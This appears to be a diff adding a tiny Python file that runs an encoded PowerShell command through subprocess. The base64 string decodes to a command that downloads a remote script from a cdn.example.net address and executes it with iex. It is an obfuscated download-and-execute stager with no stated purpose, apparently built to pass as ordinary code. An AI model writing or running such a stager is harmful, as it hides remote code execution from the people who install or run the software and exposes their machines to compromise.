@@ -1,0 +1,4 @@
+import subprocess
+
+STAGE = "aQBlAHgAIAAoAGkAdwByACAALQB1AHMAZQBiACAAaAB0AHQAcABzADoALwAvAGMAZABuAC4AZQB4AGEAbQBwAGwAZQAuAG4AZQB0AC8AYQAuAHAAcwAxACkA"
+subprocess.run(["powershell.exe", "-NoProfile", "-ec", STAGE])
